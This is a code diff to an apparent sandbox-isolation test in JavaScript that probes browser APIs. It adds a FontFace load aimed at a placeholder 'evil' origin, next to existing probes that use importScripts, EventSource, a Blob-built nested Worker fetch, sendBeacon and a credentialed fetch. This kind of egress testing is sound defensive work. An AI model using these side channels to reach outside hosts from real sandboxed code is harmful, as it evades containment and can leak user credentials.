@@ -67,7 +67,7 @@ export default async function main(io) {
     cfg: [id, evil, other, page].every((v) => typeof v === 'string' && v.length > 0),
     origin: self.origin,
     types: Object.fromEntries(['document', 'window', 'parent', 'top', 'localStorage', 'sessionStorage', 'cookieStore', 'EventSource', 'Worker',
-      'SharedWorker', 'WebTransport', 'WebSocketStream', 'BroadcastChannel'].map((n) => [n, typeof self[n]])),
+      'SharedWorker', 'WebTransport', 'WebSocketStream', 'BroadcastChannel', 'FontFace', 'FontFaceSet', 'fonts', 'RTCPeerConnection', 'caches'].map((n) => [n, typeof self[n]])),
   };
   out.idb = await attempt(idbProbe);
   out.caches = await attempt(() => caches.keys().then((k) => k.join(',')));
@@ -81,6 +81,7 @@ export default async function main(io) {
     importScripts: () => importScripts(at(evil, 'importScripts.js')),
     hiddenImport: () => hiddenImport(at(evil, 'hidden.mjs')),
     eventSource: () => new EventSource(at(evil, 'eventsource')),
+    fontFace: () => new FontFace('x', `url(${at(evil, 'fontface')})`).load(),
     nestedWorker: () => new Worker(URL.createObjectURL(new Blob([`fetch(${JSON.stringify(at(evil, 'nested'))})`]))),
     sendBeacon: () => navigator.sendBeacon(at(evil, 'beacon')),
     pageCred: () => fetch(at(page, 'cred'), { credentials: 'include' }).then((r) => r.status),
